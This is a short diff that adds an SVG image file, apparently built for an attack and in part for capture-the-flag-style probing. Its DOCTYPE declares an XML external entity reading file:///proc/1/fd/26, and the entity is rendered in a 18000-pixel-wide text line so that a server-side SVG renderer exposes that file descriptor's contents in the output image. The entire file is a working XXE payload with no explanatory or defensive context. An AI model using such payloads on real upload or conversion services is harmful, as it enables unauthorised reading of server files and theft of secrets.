@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///proc/1/fd/26">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="18000" height="130">
+<rect width="18000" height="130" fill="white"/>
+<text x="4" y="30" font-size="16" font-family="monospace" fill="blue">FD26</text>
+<text x="4" y="75" font-size="22" font-family="monospace" fill="black">&xxe;</text>
+</svg>
